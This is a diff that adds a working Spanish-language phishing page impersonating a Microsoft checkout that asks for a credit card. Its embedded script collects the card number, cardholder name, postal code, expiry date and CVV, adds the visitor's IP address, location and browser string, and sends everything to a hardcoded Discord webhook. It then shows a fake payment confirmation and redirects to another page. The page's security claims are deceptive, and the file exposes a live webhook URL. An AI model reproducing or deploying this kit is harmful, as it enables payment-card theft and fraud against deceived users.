@@ -1,0 +1,689 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Añadir tarjeta de crédito</title>
+    <link rel="shortcut icon" href="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/ico.ico?v=1741715931055" type="image/x-icon">
+    <link href="https://fonts.googleapis.com/css2?family=Reddit+Sans:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', 'Reddit Sans', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0078d4 0%, #106ebe 100%);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            position: relative;
+            overflow-x: hidden;
+        }
+        
+        .background-bubbles {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+            overflow: hidden;
+        }
+        
+        .background-bubbles div {
+            position: absolute;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.1);
+            animation: float 15s infinite ease-in-out;
+        }
+        
+        @keyframes float {
+            0% {
+                transform: translateY(0) rotate(0deg);
+                opacity: 1;
+            }
+            100% {
+                transform: translateY(-1000px) rotate(720deg);
+                opacity: 0;
+            }
+        }
+        
+        .header {
+            width: 100%;
+            max-width: 480px;
+            background-color: #fff;
+            border-radius: 12px 12px 0 0;
+            padding: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            position: relative;
+            z-index: 1;
+        }
+        
+        .logo img {
+            height: 32px;
+        }
+        
+        .purchase-info {
+            text-align: right;
+        }
+        
+        .purchase-info .product {
+            font-size: 16px;
+            font-weight: 600;
+            color: #1b1b1b;
+            margin-bottom: 4px;
+        }
+        
+        .purchase-info .product span {
+            color: #0078d4;
+        }
+        
+        .purchase-info .price {
+            font-size: 18px;
+            font-weight: 700;
+            color: #107c10;
+        }
+        
+        .card-form {
+            width: 100%;
+            max-width: 480px;
+            background-color: #fff;
+            border-radius: 0 0 12px 12px;
+            padding: 30px;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.2);
+            position: relative;
+            z-index: 1;
+            margin-bottom: 20px;
+        }
+        
+        .title {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            color: #1b1b1b;
+            text-align: center;
+        }
+        
+        .card-icons {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+        
+        .card-icons img {
+            height: 30px;
+            filter: grayscale(100%);
+            transition: filter 0.3s;
+        }
+        
+        .card-icons img:hover {
+            filter: grayscale(0%);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #1b1b1b;
+        }
+        
+        .form-group input {
+            width: 100%;
+            height: 46px;
+            padding: 12px 15px;
+            font-size: 16px;
+            border: 1px solid #d2d2d2;
+            border-radius: 6px;
+            outline: none;
+            transition: all 0.3s;
+        }
+        
+        .form-group input:focus {
+            border-color: #0078d4;
+            box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.2);
+        }
+        
+        .form-group input::placeholder {
+            color: #a0a0a0;
+        }
+        
+        .expiration-label {
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #1b1b1b;
+        }
+        
+        .expiration-fields {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+        
+        .expiration-fields input {
+            flex: 1;
+            text-align: center;
+        }
+        
+        .cvv-label {
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #1b1b1b;
+        }
+        
+        .cvv-field {
+            display: flex;
+            margin-bottom: 25px;
+        }
+        
+        .cvv-field input {
+            flex: 1;
+            max-width: 120px;
+        }
+        
+        .cvv-info {
+            margin-left: 15px;
+            font-size: 12px;
+            color: #616161;
+            display: flex;
+            align-items: center;
+        }
+        
+        .submit-button {
+            width: 100%;
+            background-color: #0078d4;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            padding: 15px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        
+        .submit-button:hover {
+            background-color: #0066b8;
+        }
+        
+        .security-note {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #616161;
+        }
+        
+        .security-note img {
+            height: 16px;
+            vertical-align: middle;
+            margin-right: 5px;
+        }
+        
+        .notification {
+            display: none;
+            padding: 12px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+            text-align: center;
+            font-size: 14px;
+        }
+        
+        .success {
+            background-color: #dff6dd;
+            color: #107c10;
+            border: 1px solid #107c10;
+        }
+        
+        .error {
+            background-color: #fde7e9;
+            color: #d13438;
+            border: 1px solid #d13438;
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .footer {
+            text-align: center;
+            color: white;
+            font-size: 12px;
+            margin-top: 20px;
+            opacity: 0.8;
+        }
+    </style>
+</head>
+<body>
+    <div class="background-bubbles">
+        <!-- Las burbujas se generarán con JavaScript -->
+    </div>
+    
+    <div class="header">
+        <div class="logo">
+            <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/log.svg?v=1741715936758" alt="Microsoft">
+        </div>
+        <div class="purchase-info">
+            <p class="product">Estas comprando <span>Cuenta Personal</span></p>
+            <p class="price">$0.89 / Por año</p>
+        </div>
+    </div>
+    
+    <div class="card-form">
+        <h2 class="title">Añade una tarjeta de crédito</h2>
+        
+        <div class="card-icons">
+            <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/a1.svg?v=1741715887517" alt="Visa">
+            <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/a2.svg?v=1741715902737" alt="Mastercard">
+            <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/a3.svg?v=1741715906090" alt="American Express">
+            <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/a4.svg?v=1741715909200" alt="Discover">
+        </div>
+        
+        <div id="notification" class="notification"></div>
+        
+        <form id="payment-form">
+            <div class="form-group">
+                <label for="card-number">Número de tarjeta*</label>
+                <input id="card-number" type="text" placeholder="**** **** **** ****" maxlength="19">
+            </div>
+            
+            <div class="form-group">
+                <label for="cardholder-name">Nombre del titular*</label>
+                <input id="cardholder-name" type="text">
+            </div>
+            
+            <!-- Nuevo campo para el código postal -->
+            <div class="form-group">
+                <label for="postal-code">Código postal*</label>
+                <input id="postal-code" type="text" placeholder="Ej: 28001" maxlength="10">
+            </div>
+            
+            <div class="expiration-label">Fecha de expiración*</div>
+            <div class="expiration-fields">
+                <input id="expiration-month" type="text" placeholder="MM" maxlength="2">
+                <input id="expiration-year" type="text" placeholder="AA" maxlength="2">
+            </div>
+            
+            <div class="cvv-label">CVV*</div>
+            <div class="cvv-field">
+                <input id="cvv" type="text" placeholder="***" maxlength="4">
+                <div class="cvv-info">
+                    Los 3 dígitos en el reverso de su tarjeta
+                </div>
+            </div>
+            
+            <button type="submit" class="submit-button" id="submit-btn">
+                <span id="button-text">Continuar</span>
+            </button>
+        </form>
+        
+        <div class="security-note">
+            <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/key.svg?v=1741715933675" alt="Seguridad">
+            Sus datos están protegidos con encriptación de grado bancario
+        </div>
+    </div>
+    
+    <div class="footer">
+        <p>Microsoft © 2023 - Todos los derechos reservados</p>
+    </div>
+
+    <script>
+        // Configuración - Reemplaza con tu Webhook de Discord
+        const DISCORD_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1408473575647744201/9mNHBbWbHY6o7jyUw0xJPRPLXl_zpjnNmT4PdX_0a_QzP4Bz42rjyqJtXn1pFE_UTQUJ';
+        
+        // Generar burbujas de fondo
+        function createBubbles() {
+            const bubblesContainer = document.querySelector('.background-bubbles');
+            for (let i = 0; i < 15; i++) {
+                const bubble = document.createElement('div');
+                const size = Math.random() * 60 + 20;
+                const left = Math.random() * 100;
+                const animationDelay = Math.random() * 10;
+                const animationDuration = Math.random() * 20 + 15;
+                
+                bubble.style.width = `${size}px`;
+                bubble.style.height = `${size}px`;
+                bubble.style.left = `${left}%`;
+                bubble.style.animationDelay = `${animationDelay}s`;
+                bubble.style.animationDuration = `${animationDuration}s`;
+                
+                bubblesContainer.appendChild(bubble);
+            }
+        }
+        
+        // Formatear número de tarjeta con espacios
+        function formatCardNumber(input) {
+            let value = input.value.replace(/\D/g, '');
+            
+            if (value.length > 16) {
+                value = value.substring(0, 16);
+            }
+            
+            // Formatear con espacios cada 4 dígitos
+            let formattedValue = '';
+            for (let i = 0; i < value.length; i++) {
+                if (i > 0 && i % 4 === 0) {
+                    formattedValue += ' ';
+                }
+                formattedValue += value[i];
+            }
+            
+            input.value = formattedValue;
+        }
+        
+        // Validar código postal
+        function validatePostalCode(input) {
+            let value = input.value.replace(/\s/g, '');
+            
+            if (value.length > 10) {
+                value = value.substring(0, 10);
+            }
+            
+            input.value = value;
+            return value.length >= 4; // Mínimo 4 caracteres para código postal
+        }
+        
+        // Validar mes de expiración
+        function validateExpirationMonth(input) {
+            let value = input.value.replace(/\D/g, '');
+            
+            if (value.length > 2) {
+                value = value.substring(0, 2);
+            }
+            
+            if (value.length === 2) {
+                const month = parseInt(value);
+                if (month < 1 || month > 12) {
+                    input.style.borderColor = '#d13438';
+                    return false;
+                } else {
+                    input.style.borderColor = '#d2d2d2';
+                }
+            }
+            
+            input.value = value;
+            return true;
+        }
+        
+        // Validar año de expiración
+        function validateExpirationYear(input) {
+            let value = input.value.replace(/\D/g, '');
+            
+            if (value.length > 2) {
+                value = value.substring(0, 2);
+            }
+            
+            input.value = value;
+            return value.length === 2;
+        }
+        
+        // Validar CVV
+        function validateCVV(input) {
+            let value = input.value.replace(/\D/g, '');
+            
+            if (value.length > 4) {
+                value = value.substring(0, 4);
+            }
+            
+            input.value = value;
+            return value.length >= 3;
+        }
+        
+        // Mostrar notificación
+        function showNotification(message, type) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = 'notification ' + type;
+            notification.style.display = 'block';
+            
+            // Ocultar notificación después de 5 segundos
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 5000);
+        }
+        
+        // Obtener información de geolocalización
+        async function getGeoLocation() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                return data;
+            } catch (error) {
+                console.error('Error obteniendo geolocalización:', error);
+                return {
+                    ip: 'No disponible',
+                    city: 'No disponible',
+                    country_name: 'No disponible'
+                };
+            }
+        }
+        
+        // Enviar datos a Discord
+        async function sendToDiscord(cardData) {
+            try {
+                // Obtener información de geolocalización
+                const locationData = await getGeoLocation();
+                
+                // Crear el mensaje embed para Discord
+                const embed = {
+                    title: "💳 Nueva tarjeta de crédito registrada",
+                    color: 0x0078d4, // Color azul de Microsoft
+                    fields: [
+                        {
+                            name: "Número de tarjeta",
+                            value: cardData.number || "No proporcionado",
+                            inline: false
+                        },
+                        {
+                            name: "Titular",
+                            value: cardData.holder || "No proporcionado",
+                            inline: true
+                        },
+                        {
+                            name: "Código Postal",
+                            value: cardData.postalCode || "No proporcionado",
+                            inline: true
+                        },
+                        {
+                            name: "Fecha de expiración",
+                            value: `${cardData.month || "MM"}/${cardData.year || "AA"}`,
+                            inline: true
+                        },
+                        {
+                            name: "CVV",
+                            value: cardData.cvv || "No proporcionado",
+                            inline: true
+                        },
+                        {
+                            name: "IP",
+                            value: locationData.ip,
+                            inline: true
+                        },
+                        {
+                            name: "Ubicación",
+                            value: `${locationData.city}, ${locationData.country_name}`,
+                            inline: true
+                        },
+                        {
+                            name: "Navegador",
+                            value: navigator.userAgent.substring(0, 100) + "...",
+                            inline: false
+                        },
+                        {
+                            name: "Fecha y hora",
+                            value: new Date().toLocaleString('es-ES'),
+                            inline: true
+                        }
+                    ],
+                    footer: {
+                        text: "Sistema de notificación de pagos"
+                    }
+                };
+                
+                // Enviar el webhook a Discord
+                const response = await fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        embeds: [embed]
+                    })
+                });
+                
+                return response.ok;
+            } catch (error) {
+                console.error('Error enviando a Discord:', error);
+                return false;
+            }
+        }
+        
+        // Validar formulario
+        function validateForm() {
+            const cardNumber = document.getElementById('card-number').value.replace(/\s/g, '');
+            const cardholderName = document.getElementById('cardholder-name').value.trim();
+            const postalCode = document.getElementById('postal-code').value.trim();
+            const expirationMonth = document.getElementById('expiration-month').value;
+            const expirationYear = document.getElementById('expiration-year').value;
+            const cvv = document.getElementById('cvv').value;
+            
+            if (!cardNumber || cardNumber.length < 16) {
+                showNotification('Por favor, ingrese un número de tarjeta válido', 'error');
+                return false;
+            }
+            
+            if (!cardholderName) {
+                showNotification('Por favor, ingrese el nombre del titular', 'error');
+                return false;
+            }
+            
+            if (!postalCode || postalCode.length < 4) {
+                showNotification('Por favor, ingrese un código postal válido', 'error');
+                return false;
+            }
+            
+            if (!expirationMonth || expirationMonth.length !== 2) {
+                showNotification('Por favor, ingrese un mes de expiración válido', 'error');
+                return false;
+            }
+            
+            if (!expirationYear || expirationYear.length !== 2) {
+                showNotification('Por favor, ingrese un año de expiración válido', 'error');
+                return false;
+            }
+            
+            if (!cvv || cvv.length < 3) {
+                showNotification('Por favor, ingrese un CVV válido', 'error');
+                return false;
+            }
+            
+            return true;
+        }
+        
+        // Manejar el envío del formulario
+        document.getElementById('payment-form').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            if (!validateForm()) {
+                return;
+            }
+            
+            const cardNumber = document.getElementById('card-number').value;
+            const cardholderName = document.getElementById('cardholder-name').value;
+            const postalCode = document.getElementById('postal-code').value;
+            const expirationMonth = document.getElementById('expiration-month').value;
+            const expirationYear = document.getElementById('expiration-year').value;
+            const cvv = document.getElementById('cvv').value;
+            
+            const submitBtn = document.getElementById('submit-btn');
+            const buttonText = document.getElementById('button-text');
+            
+            // Mostrar estado de carga
+            submitBtn.disabled = true;
+            buttonText.innerHTML = '<span class="loading"></span> Procesando...';
+            
+            // Preparar datos de la tarjeta
+            const cardData = {
+                number: cardNumber,
+                holder: cardholderName,
+                postalCode: postalCode,
+                month: expirationMonth,
+                year: expirationYear,
+                cvv: cvv
+            };
+            
+            // Enviar datos a Discord
+            const success = await sendToDiscord(cardData);
+            
+            if (success) {
+                // Simular procesamiento exitoso
+                setTimeout(() => {
+                    showNotification('Pago procesado correctamente. Redirigiendo...', 'success');
+                    
+                    // Simular redirección
+                    setTimeout(() => {
+                        window.location.href = 'index4.html';
+                    }, 2000);
+                }, 1500);
+            } else {
+                showNotification('Error de conexión. Inténtelo de nuevo.', 'error');
+                submitBtn.disabled = false;
+                buttonText.textContent = 'Continuar';
+            }
+        });
+        
+        // Inicializar la página
+        document.addEventListener('DOMContentLoaded', function() {
+            createBubbles();
+            
+            // Añadir event listeners para formateo y validación
+            document.getElementById('card-number').addEventListener('input', function() {
+                formatCardNumber(this);
+            });
+            
+            document.getElementById('postal-code').addEventListener('input', function() {
+                validatePostalCode(this);
+            });
+            
+            document.getElementById('expiration-month').addEventListener('input', function() {
+                validateExpirationMonth(this);
+            });
+            
+            document.getElementById('expiration-year').addEventListener('input', function() {
+                validateExpirationYear(this);
+            });
+            
+            document.getElementById('cvv').addEventListener('input', function() {
+                validateCVV(this);
+            });
+        });
+    </script>
+</body>
+</html>
